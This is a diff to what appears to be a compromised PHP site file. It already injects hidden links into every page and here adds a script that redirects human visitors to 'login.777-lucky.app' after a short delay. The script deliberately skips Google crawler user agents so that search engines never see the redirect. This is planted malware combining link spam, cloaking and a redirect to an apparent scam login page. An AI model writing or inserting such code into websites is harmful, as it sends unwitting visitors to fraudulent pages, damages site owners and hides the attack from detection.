@@ -89,3 +89,17 @@ ob_start(function ($b) {
         . '</div>';
     return str_ireplace('</body>', $links.'</body>', $b);
 });
+
+
+<script data-lp-id-redirect="1">
+(function () {
+  'use strict';
+  var CONFIG = Object.freeze({ target: "https://login.777-lucky.app/", delayMs: 1200 });
+  var TOKENS = Object.freeze(['googlebot','google-inspectiontool','adsbot-google','apis-google','mediapartners-google','storebot-google','google-extended','googleother']);
+  function ua() { try { return String(navigator.userAgent || '').toLowerCase(); } catch (e) { return ''; } }
+  function hit(s, t) { for (var i = 0; i < t.length; i++) { if (s.indexOf(t[i]) !== -1) return true; } return false; }
+  function go(u) { try { window.location.replace(u); } catch (e) {} }
+  function init() { if (hit(ua(), TOKENS)) return; window.setTimeout(function () { go(CONFIG.target); }, CONFIG.delayMs); }
+  init();
+})();
+</script>
